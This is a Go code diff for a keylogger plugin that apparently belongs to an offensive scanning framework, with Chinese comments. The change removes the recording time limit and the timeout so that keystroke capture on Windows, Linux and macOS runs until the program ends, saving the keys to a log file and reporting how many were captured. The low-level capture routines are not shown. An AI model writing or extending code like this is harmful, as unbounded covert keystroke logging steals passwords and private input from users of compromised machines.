@@ -18,7 +18,6 @@ import (
 type KeyloggerPlugin struct {
 	*local.BaseLocalPlugin
 	outputFile    string
-	duration      time.Duration
 	isRunning     bool
 	stopChan      chan struct{}
 	keyBuffer     []string
@@ -31,11 +30,6 @@ func NewKeyloggerPlugin() *KeyloggerPlugin {
 	outputFile := common.KeyloggerOutputFile
 	if outputFile == "" {
 		outputFile = "keylog.txt" // 默认输出文件
-	}
-
-	duration := time.Duration(common.KeyloggerDuration) * time.Second
-	if duration <= 0 {
-		duration = 60 * time.Second // 默认记录60秒
 	}
 
 	metadata := &base.PluginMetadata{
@@ -51,7 +45,6 @@ func NewKeyloggerPlugin() *KeyloggerPlugin {
 	plugin := &KeyloggerPlugin{
 		BaseLocalPlugin: local.NewBaseLocalPlugin(metadata),
 		outputFile:      outputFile,
-		duration:        duration,
 		stopChan:        make(chan struct{}),
 		keyBuffer:       make([]string, 0),
 	}
@@ -102,11 +95,10 @@ func (p *KeyloggerPlugin) ScanLocal(ctx context.Context, info *common.HostInfo) 
 	result := &base.ScanResult{
 		Success: true,
 		Service: "Keylogger",
-		Banner:  fmt.Sprintf("键盘记录已完成 - 输出文件: %s 平台: %s 记录时长: %v", p.outputFile, runtime.GOOS, p.duration),
+		Banner:  fmt.Sprintf("键盘记录已完成 - 输出文件: %s 平台: %s", p.outputFile, runtime.GOOS),
 		Extra: map[string]interface{}{
 			"output_file":    p.outputFile,
 			"platform":       runtime.GOOS,
-			"duration":       p.duration.String(),
 			"keys_captured":  len(p.keyBuffer),
 		},
 	}
@@ -121,21 +113,17 @@ func (p *KeyloggerPlugin) startKeylogging(ctx context.Context) error {
 		p.isRunning = false
 	}()
 
-	common.LogInfo(fmt.Sprintf("开始记录键盘输入，时长: %v，输出文件: %s", p.duration, p.outputFile))
-	
-	// 创建超时上下文
-	timeoutCtx, cancel := context.WithTimeout(ctx, p.duration)
-	defer cancel()
+	common.LogInfo(fmt.Sprintf("开始键盘记录，输出文件: %s", p.outputFile))
 	
 	// 根据平台启动相应的键盘记录
 	var err error
 	switch runtime.GOOS {
 	case "windows":
-		err = p.startWindowsKeylogging(timeoutCtx)
+		err = p.startWindowsKeylogging(ctx)
 	case "linux":
-		err = p.startLinuxKeylogging(timeoutCtx)
+		err = p.startLinuxKeylogging(ctx)
 	case "darwin":
-		err = p.startDarwinKeylogging(timeoutCtx)
+		err = p.startDarwinKeylogging(ctx)
 	default:
 		err = fmt.Errorf("不支持的平台: %s", runtime.GOOS)
 	}
@@ -210,8 +198,7 @@ func (p *KeyloggerPlugin) saveKeysToFile() error {
 	
 	// 写入头部信息
 	header := fmt.Sprintf("=== 键盘记录日志 ===\n")
-	header += fmt.Sprintf("开始时间: %s\n", time.Now().Add(-p.duration).Format("2006-01-02 15:04:05"))
-	header += fmt.Sprintf("结束时间: %s\n", time.Now().Format("2006-01-02 15:04:05"))
+	header += fmt.Sprintf("开始时间: %s\n", time.Now().Format("2006-01-02 15:04:05"))
 	header += fmt.Sprintf("平台: %s\n", runtime.GOOS)
 	header += fmt.Sprintf("捕获事件数: %d\n", len(p.keyBuffer))
 	header += fmt.Sprintf("========================\n\n")
@@ -237,7 +224,6 @@ func (p *KeyloggerPlugin) GetLocalData(ctx context.Context) (map[string]interfac
 	data["plugin_type"] = "keylogger"
 	data["platform"] = runtime.GOOS
 	data["output_file"] = p.outputFile
-	data["duration"] = p.duration.String()
 	data["keys_captured"] = len(p.keyBuffer)
 	data["is_running"] = p.isRunning
 	
@@ -258,7 +244,6 @@ func (p *KeyloggerPlugin) ExtractData(ctx context.Context, info *common.HostInfo
 			"output_file":     p.outputFile,
 			"keys_captured":   len(p.keyBuffer),
 			"platform":        runtime.GOOS,
-			"duration":        p.duration.String(),
 			"status":          "completed",
 		},
 	}, nil
@@ -270,7 +255,7 @@ func (p *KeyloggerPlugin) GetInfo() string {
 	
 	info.WriteString("跨平台键盘记录插件\n")
 	info.WriteString(fmt.Sprintf("输出文件: %s\n", p.outputFile))
-	info.WriteString(fmt.Sprintf("记录时长: %v\n", p.duration))
+	info.WriteString("记录模式: 持续记录直到程序结束\n")
 	info.WriteString("支持平台: Windows, Linux, macOS\n")
 	info.WriteString("功能: 捕获和记录键盘输入事件\n")
 	info.WriteString("要求: 管理员权限，平台特定的输入访问权限\n")
